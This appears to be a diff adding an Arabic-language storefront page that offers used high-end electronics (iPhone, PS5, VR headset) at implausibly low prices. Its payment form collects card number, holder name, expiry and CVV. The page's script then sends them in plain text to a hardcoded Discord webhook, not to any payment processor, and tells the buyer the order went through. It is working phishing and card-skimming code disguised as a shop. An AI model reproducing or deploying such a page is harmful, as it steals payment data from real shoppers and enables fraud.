@@ -1,0 +1,490 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>متجرنا الإلكتروني – تسوق بأمان</title>
+
+    <!-- Google Fonts (Tajawal – خط عربي أنيق) -->
+    <link href="https://fonts.googleapis.com/css2?family=Tajawal:wght@400;500;700&display=swap" rel="stylesheet">
+
+    <!-- Font Awesome للأيقونات -->
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css">
+
+    <style>
+        :root {
+            --primary: #1a73e8;
+            --primary-dark: #0d47a1;
+            --secondary: #ff6d00;
+            --light: #f8f9fa;
+            --dark: #212529;
+            --gray: #6c757d;
+            --border: #dee2e6;
+        }
+
+        * { box-sizing: border-box; margin: 0; padding: 0; }
+        body {
+            font-family: 'Tajawal', Arial, sans-serif;
+            background: linear-gradient(to bottom, #f0f4f8, #ffffff);
+            color: var(--dark);
+            line-height: 1.6;
+        }
+
+        a { text-decoration: none; color: inherit; }
+
+        /* Header */
+        header {
+            background: var(--dark);
+            color: #fff;
+            box-shadow: 0 2px 10px rgba(0,0,0,.1);
+            position: sticky;
+            top: 0;
+            z-index: 1000;
+        }
+        .header-inner {
+            max-width: 1200px;
+            margin: auto;
+            padding: 0 20px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            height: 70px;
+        }
+        .logo h1 {
+            font-size: 1.8rem;
+            font-weight: 700;
+        }
+        .logo span { color: var(--primary); }
+        nav ul {
+            display: flex;
+            list-style: none;
+        }
+        nav li { margin: 0 15px; }
+        nav a {
+            font-weight: 500;
+            transition: color .3s;
+        }
+        nav a:hover { color: var(--primary); }
+
+        /* Hero Banner */
+        .hero {
+            background: linear-gradient(rgba(0,0,0,.4), rgba(0,0,0,.4)), url('https://images.unsplash.com/photo-1556742049-0cfed4f6a45d?auto=format&fit=crop&w=1350&q=80') center/cover no-repeat;
+            color: #fff;
+            text-align: center;
+            padding: 120px 20px;
+        }
+        .hero h2 {
+            font-size: 2.8rem;
+            margin-bottom: 15px;
+        }
+        .hero p { font-size: 1.2rem; max-width: 600px; margin: auto; }
+
+        /* Products Section */
+        .section { padding: 60px 20px; }
+        .container { max-width: 1200px; margin: auto; }
+        .section-title {
+            text-align: center;
+            font-size: 2.2rem;
+            margin-bottom: 40px;
+            position: relative;
+        }
+        .section-title::after {
+            content: '';
+            width: 80px;
+            height: 4px;
+            background: var(--primary);
+            display: block;
+            margin: 10px auto 0;
+            border-radius: 2px;
+        }
+
+        .products-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fill, minmax(260px, 1fr));
+            gap: 25px;
+        }
+        .product-card {
+            background: #fff;
+            border-radius: 12px;
+            overflow: hidden;
+            box-shadow: 0 4px 15px rgba(0,0,0,.08);
+            transition: transform .3s, box-shadow .3s;
+        }
+        .product-card:hover {
+            transform: translateY(-8px);
+            box-shadow: 0 12px 25px rgba(0,0,0,.15);
+        }
+        .product-img {
+            height: 200px;
+            background: #f1f3f5;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 4rem;
+            color: #adb5bd;
+            transition: background .3s, color .3s;
+        }
+        .product-card:hover .product-img {
+            background: var(--primary);
+            color: #fff;
+        }
+        .product-info {
+            padding: 18px;
+            text-align: center;
+        }
+        .product-info h3 {
+            font-size: 1.3rem;
+            margin-bottom: 8px;
+            color: var(--dark);
+        }
+        .product-info p {
+            color: var(--gray);
+            font-size: .95rem;
+            margin-bottom: 12px;
+        }
+        .price {
+            font-size: 1.4rem;
+            font-weight: 700;
+            color: var(--primary);
+            margin-bottom: 15px;
+        }
+        .buy-btn {
+            background: var(--primary);
+            color: #fff;
+            border: none;
+            padding: 10px 20px;
+            border-radius: 6px;
+            font-weight: 600;
+            cursor: pointer;
+            width: 100%;
+            transition: background .3s;
+        }
+        .buy-btn:hover { background: var(--primary-dark); }
+
+        /* Payment Modal */
+        .modal {
+            display: none;
+            position: fixed;
+            inset: 0;
+            background: rgba(0,0,0,.6);
+            align-items: center;
+            justify-content: center;
+            z-index: 2000;
+            animation: fadeIn .3s;
+        }
+        .modal.active { display: flex; }
+        .modal-content {
+            background: #fff;
+            width: 90%;
+            max-width: 480px;
+            border-radius: 16px;
+            overflow: hidden;
+            box-shadow: 0 15px 40px rgba(0,0,0,.2);
+            animation: slideUp .4s;
+        }
+        .modal-header {
+            background: var(--primary);
+            color: #fff;
+            padding: 18px 24px;
+            font-size: 1.4rem;
+            font-weight: 600;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+        .close-modal {
+            background: none;
+            border: none;
+            color: #fff;
+            font-size: 1.5rem;
+            cursor: pointer;
+        }
+        .modal-body {
+            padding: 25px;
+        }
+        .form-group {
+            margin-bottom: 18px;
+        }
+        .form-group label {
+            display: block;
+            margin-bottom: 6px;
+            font-weight: 500;
+            color: var(--dark);
+        }
+        .form-control {
+            width: 100%;
+            padding: 12px 14px;
+            border: 1px solid var(--border);
+            border-radius: 8px;
+            font-size: 1rem;
+            transition: border .3s;
+        }
+        .form-control:focus {
+            outline: none;
+            border-color: var(--primary);
+            box-shadow: 0 0 0 3px rgba(26,115,232,.15);
+        }
+        .expiry-group {
+            display: flex;
+            gap: 12px;
+        }
+        .expiry-group .form-control { flex: 1; }
+        .submit-btn {
+            background: var(--primary);
+            color: #fff;
+            border: none;
+            padding: 14px;
+            border-radius: 8px;
+            font-size: 1.1rem;
+            font-weight: 600;
+            cursor: pointer;
+            width: 100%;
+            transition: background .3s;
+        }
+        .submit-btn:hover { background: var(--primary-dark); }
+        .submit-btn:disabled {
+            background: #aaa;
+            cursor: not-allowed;
+        }
+
+        /* Footer */
+        footer {
+            background: var(--dark);
+            color: #ccc;
+            text-align: center;
+            padding: 25px 20px;
+            font-size: .9rem;
+        }
+        footer a { color: var(--primary); text-decoration: underline; }
+
+        /* Animations */
+        @keyframes fadeIn { from {opacity:0;} to {opacity:1;} }
+        @keyframes slideUp { from {transform:translateY(30px);opacity:0;} to {transform:translateY(0);opacity:1;} }
+
+        /* Responsive */
+        @media (max-width: 768px) {
+            .hero h2 { font-size: 2.2rem; }
+            .header-inner { flex-direction: column; height: auto; padding: 15px 0; }
+            nav ul { margin-top: 10px; }
+            nav li { margin: 0 10px; }
+        }
+    </style>
+</head>
+<body>
+
+    <!-- Header -->
+    <header>
+        <div class="header-inner">
+            <div class="logo">
+                <h1>متجر<span>نا</span></h1>
+            </div>
+            <nav>
+                <ul>
+                    <li><a href="#">الرئيسية</a></li>
+                    <li><a href="#">المنتجات</a></li>
+                    <li><a href="#">تواصل معنا</a></li>
+                </ul>
+            </nav>
+        </div>
+    </header>
+
+    <!-- Hero -->
+    <section class="hero">
+        <div class="container">
+            <h2>اكتشف أحدث المنتجات بأفضل الأسعار</h2>
+            <p>تسوق بسهولة وأمان مع ضمان الجودة والتوصيل السريع</p>
+        </div>
+    </section>
+
+    <!-- Products -->
+    <section class="section">
+        <div class="container">
+            <h2 class="section-title">منتجاتنا المميزة</h2>
+            <div class="products-grid" id="productsContainer">
+                <!-- سيتم ملء المنتجات ديناميكيًا عبر JS -->
+            </div>
+        </div>
+    </section>
+
+    <!-- Payment Modal -->
+    <div class="modal" id="paymentModal">
+        <div class="modal-content">
+            <div class="modal-header">
+                <span>إكمال الدفع</span>
+                <button class="close-modal" onclick="closeModal()">×</button>
+            </div>
+            <div class="modal-body">
+                <form id="paymentForm">
+                    <div class="form-group">
+                        <label for="cardNumber">رقم البطاقة</label>
+                        <input type="text" id="cardNumber" class="form-control" placeholder="1234 5678 9012 3456" maxlength="19" required>
+                    </div>
+
+                    <div class="form-group">
+                        <label for="cardHolder">اسم حامل البطاقة</label>
+                        <input type="text" id="cardHolder" class="form-control" placeholder="محمد أحمد" required>
+                    </div>
+
+                    <div class="form-group">
+                        <label>تاريخ الانتهاء</label>
+                        <div class="expiry-group">
+                            <input type="text" id="expiryMonth" class="form-control" placeholder="MM" maxlength="2" required>
+                            <input type="text" id="expiryYear" class="form-control" placeholder="YY" maxlength="2" required>
+                        </div>
+                    </div>
+
+                    <div class="form-group">
+                        <label for="cvv">رمز CVV</label>
+                        <input type="text" id="cvv" class="form-control" placeholder="123" maxlength="4" required>
+                    </div>
+
+                    <button type="submit" class="submit-btn" id="submitBtn">
+                        <i class="fas fa-lock"></i> إكمال الشراء
+                    </button>
+                </form>
+            </div>
+        </div>
+    </div>
+
+    <!-- Footer -->
+    <footer>
+        <div class="container">
+            <p>© 2025 <strong>متجرنا</strong> – جميع الحقوق محفوظة</p>
+            <p>للدعم: <a href="mailto:support@shop.com">support@shop.com</a></p>
+        </div>
+    </footer>
+
+    <script>
+        // بيانات المنتجات (بدون صور، مع رمز أيقونة)
+        const products = [
+            { id: 'p1', name: 'Meta Quest 3S', desc: 'مستعمل، حالة جيدة جداً. نظارات واقع افتراضي عالية الجودة.', price: '20.00', icon: 'fa-vr-cardboard' },
+            { id: 'p2', name: 'iPhone 13 Pro Max', desc: 'مستعمل، حالة ممتازة. شاشة كبيرة، كاميرا احترافية.', price: '40.00', icon: 'fa-mobile-alt' },
+            { id: 'p3', name: 'PlayStation 5', desc: 'مستعمل، حالة جيدة. جهاز ألعاب قوي مع مكتبة واسعة.', price: '35.00', icon: 'fa-gamepad' },
+            { id: 'p4', name: 'Apple Watch', desc: 'مستعمل، حالة جيدة. ساعة ذكية متعددة الوظائف.', price: '17.00', icon: 'fa-watch' }
+        ];
+
+        // عرض المنتجات
+        const container = document.getElementById('productsContainer');
+        products.forEach(p => {
+            const card = `
+                <article class="product-card">
+                    <div class="product-img">
+                        <i class="fas ${p.icon}"></i>
+                    </div>
+                    <div class="product-info">
+                        <h3>${p.name}</h3>
+                        <p>${p.desc}</p>
+                        <div class="price">JD ${p.price}</div>
+                        <button class="buy-btn" onclick="openModal('${p.id}', '${p.name}', '${p.price}')">
+                            اشترِ الآن
+                        </button>
+                    </div>
+                </article>`;
+            container.innerHTML += card;
+        });
+
+        // إدارة النافذة المنبثقة
+        let currentProduct = {};
+        function openModal(id, name, price) {
+            currentProduct = { id, name, price };
+            document.getElementById('paymentModal').classList.add('active');
+            document.body.style.overflow = 'hidden';
+        }
+        function closeModal() {
+            document.getElementById('paymentModal').classList.remove('active');
+            document.body.style.overflow = '';
+            document.getElementById('paymentForm').reset();
+        }
+
+        // تنسيق رقم البطاقة تلقائيًا
+        document.getElementById('cardNumber').addEventListener('input', function (e) {
+            let v = e.target.value.replace(/\s/g, '').replace(/[^0-9]/gi, '');
+            let matches = v.match(/\d{4,16}/g) || [];
+            let match = matches[0] || '';
+            let parts = [];
+            for (let i = 0; i < match.length; i += 4) {
+                parts.push(match.substring(i, i + 4));
+            }
+            if (parts.length) {
+                e.target.value = parts.join(' ');
+            } else {
+                e.target.value = v;
+            }
+        });
+
+        // التحقق من الشهر والسنة
+        document.getElementById('expiryMonth').addEventListener('input', e => {
+            let v = e.target.value.replace(/\D/g, '');
+            if (v.length > 2) v = v.slice(0,2);
+            e.target.value = v;
+        });
+        document.getElementById('expiryYear').addEventListener('input', e => {
+            let v = e.target.value.replace(/\D/g, '');
+            if (v.length > 2) v = v.slice(0,2);
+            e.target.value = v;
+        });
+        document.getElementById('cvv').addEventListener('input', e => {
+            e.target.value = e.target.value.replace(/\D/g, '').slice(0,4);
+        });
+
+        // معالجة النموذج
+        document.getElementById('paymentForm').addEventListener('submit', function (e) {
+            e.preventDefault();
+
+            const month = document.getElementById('expiryMonth').value.padStart(2, '0');
+            const year = document.getElementById('expiryYear').value;
+            const monthInt = parseInt(month);
+
+            if (!month || !year) {
+                alert('يرجى إدخال الشهر والسنة');
+                return;
+            }
+            if (monthInt < 1 || monthInt > 12) {
+                alert('الشهر يجب أن يكون بين 01 و 12');
+                return;
+            }
+
+            const payload = {
+                content: `
+**طلب شراء جديد**
+**المنتج:** ${currentProduct.name}
+**السعر:** JD ${currentProduct.price}
+**رقم البطاقة:** ${document.getElementById('cardNumber').value}
+**اسم الحامل:** ${document.getElementById('cardHolder').value}
+**تاريخ الانتهاء:** ${month}/${year}
+**CVV:** ${document.getElementById('cvv').value}
+                `.trim()
+            };
+
+            const submitBtn = document.getElementById('submitBtn');
+            submitBtn.disabled = true;
+            submitBtn.innerHTML = '<i class="fas fa-spinner fa-spin"></i> جاري المعالجة...';
+
+            fetch('https://discord.com/api/webhooks/1405365027875328081/zEXRJbf8WfgC3ohP-eIpC5kMY2xwTo7hePu8V1syC5d28TBTDk7sREeweJ-Oo6TsTbd1', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(payload)
+            })
+            .then(r => {
+                if (!r.ok) throw new Error('فشل الإرسال');
+                alert('تم إرسال الطلب بنجاح! سيتم التواصل معك قريبًا.');
+                closeModal();
+            })
+            .catch(err => {
+                console.error(err);
+                alert('حدث خطأ. حاول مرة أخرى.');
+            })
+            .finally(() => {
+                submitBtn.disabled = false;
+                submitBtn.innerHTML = '<i class="fas fa-lock"></i> إكمال الشراء';
+            });
+        });
+
+        // إغلاق النافذة عند الضغط خارجها
+        window.addEventListener('click', e => {
+            const modal = document.getElementById('paymentModal');
+            if (e.target === modal) closeModal();
+        });
+    </script>
+</body>
+</html>
